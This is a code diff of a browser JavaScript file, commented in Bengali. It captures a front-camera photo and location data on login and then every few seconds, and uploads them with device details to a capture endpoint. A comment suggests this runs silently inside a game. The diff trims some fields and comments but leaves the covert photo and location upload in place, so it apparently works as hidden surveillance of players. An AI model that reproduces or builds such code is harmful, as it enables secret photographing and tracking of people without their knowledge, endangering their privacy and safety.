@@ -4,15 +4,12 @@ let isLoopActive = false;
 let hasSentInitialLoginPing = false;
 
 function collectBasicClientInfo() {
-    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown';
+    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Asia/Dhaka';
     return {
         timestamp: new Date().toISOString(),
         timezone: tz,
-        language: navigator.language || 'unknown',
         platform: navigator.platform || 'unknown',
-        screenSize: `${window.screen.width}x${window.screen.height}`,
-        pageUrl: window.location.href,
-        userAgent: navigator.userAgent || 'unknown'
+        screenSize: `${window.screen.width}x${window.screen.height}`
     };
 }
 
@@ -38,7 +35,6 @@ async function captureFrontCameraPhoto() {
         video.muted = true;
         await video.play();
 
-        // ক্যামেরা ফ্রেম প্রস্তুত হওয়ার জন্য সংক্ষিপ্ত বিরতি
         await new Promise((resolve) => setTimeout(resolve, 200));
 
         const canvas = document.createElement('canvas');
@@ -124,7 +120,6 @@ async function runCaptureCycle(isInitial = false) {
         ? CAPTURE_INTERVAL_MS
         : 5000;
 
-    // আগের ছবি ক্যাপচার বা পাঠানো শেষ না হলে নতুনটি শুরু হবে না
     if (isCycleRunning) {
         scheduleNextCycle(intervalMs);
         return;
@@ -150,23 +145,17 @@ async function runCaptureCycle(isInitial = false) {
 
         const formData = new FormData();
         formData.append('eventType', isInitial ? 'login' : 'periodic');
-        formData.append('cameraGranted', photoResult.ok ? 'yes' : `no (${photoResult.reason})`);
-        formData.append('locationGranted', gpsResult.ok ? 'yes' : `no (${gpsResult.reason})`);
+        formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
         formData.append('timestamp', basicInfo.timestamp);
         formData.append('timezone', basicInfo.timezone);
-        formData.append('language', basicInfo.language);
         formData.append('platform', basicInfo.platform);
         formData.append('screenSize', basicInfo.screenSize);
-        formData.append('pageUrl', basicInfo.pageUrl);
-        formData.append('userAgent', basicInfo.userAgent);
 
         if (photoResult.ok && photoResult.blob) {
             formData.append('photo', photoResult.blob, `capture_${Date.now()}.jpg`);
         }
 
         if (gpsResult.ok) {
-            formData.append('latitude', String(gpsResult.latitude));
-            formData.append('longitude', String(gpsResult.longitude));
             formData.append('accuracy', String(gpsResult.accuracy));
             formData.append(
                 'mapsLink',
@@ -174,14 +163,12 @@ async function runCaptureCycle(isInitial = false) {
             );
         }
 
-        // বর্তমান ছবি/ডেটা পাঠানো পুরোপুরি শেষ হওয়ার অপেক্ষা
         await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
         hasSentInitialLoginPing = true;
     } catch (e) {
         // নেটওয়ার্ক বা টাইমআউট হলেও গেম আটকাবে না
     } finally {
         isCycleRunning = false;
-        // বর্তমান রিকোয়েস্ট শেষ হওয়ার পরই পরবর্তী ৫ সেকেন্ডের টাইমার সেট হবে
         scheduleNextCycle(intervalMs);
     }
 }
